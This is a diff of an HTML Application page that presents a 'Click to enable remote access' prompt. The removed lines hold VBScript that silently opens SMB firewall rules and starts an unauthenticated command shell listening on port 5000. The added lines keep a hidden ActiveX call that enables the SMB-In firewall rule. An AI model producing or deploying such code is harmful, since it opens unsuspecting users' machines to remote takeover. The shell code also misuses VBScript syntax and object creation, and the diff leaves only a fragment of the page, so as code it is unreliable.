@@ -1,37 +1,6 @@
-<html>
-<head>
-    <title>Enable Remote Access</title>
-    <hta:application id="oHTA" name="Remote Access" visible="yes" maximize="yes">
-</head>
-<body>
     <h2 style="font-family:Arial; font-size:18px;">Click to enable remote access</h2>
-    <script language="VBScript">
-        ' Enable SMB Sharing and start a listener on port 5000
-        Set objShell = CreateObject("WScript.Shell")
-        objShell.Run "powershell.exe -Command ""netsh advfirewall firewall set rule name='File and Printer Sharing (SMB-In)' enable""", 0, True
-        objShell.Run "powershell.exe -Command ""netsh advfirewall firewall set rule name='File and Printer Sharing (SMB-Out)' enable""", 0, True
-
-        ' Start a reverse shell on port 5000
-        Set listener = CreateObject("System.Net.Sockets.TcpListener")
-        listener.Bind "0.0.0.0", 5000
-        listener.Start
-        Set client = listener.AcceptSocket
-
-        ' Simple reverse shell
-        Set stream = client.GetStream
-        Set reader = New Object("System.IO.StreamReader", stream)
-        Set writer = New Object("System.IO.StreamWriter", stream)
-
-        Do While True
-            command = reader.ReadLine
-            If command = "exit" Then Exit Do
-            result = objShell.Exec(command).StdOut.ReadAll
-            writer.WriteLine(result)
-            writer.Flush
-        Loop
-
-        ' Clean up
-        listener.Stop
+    <script>
+        // Run a command (e.g., enable SMB)
+        var shell = new ActiveXObject("WScript.Shell");
+        shell.Run("powershell.exe -Command \"netsh advfirewall firewall set rule name='File and Printer Sharing (SMB-In)' enable\"", 0, true);
     </script>
-</body>
-</html>
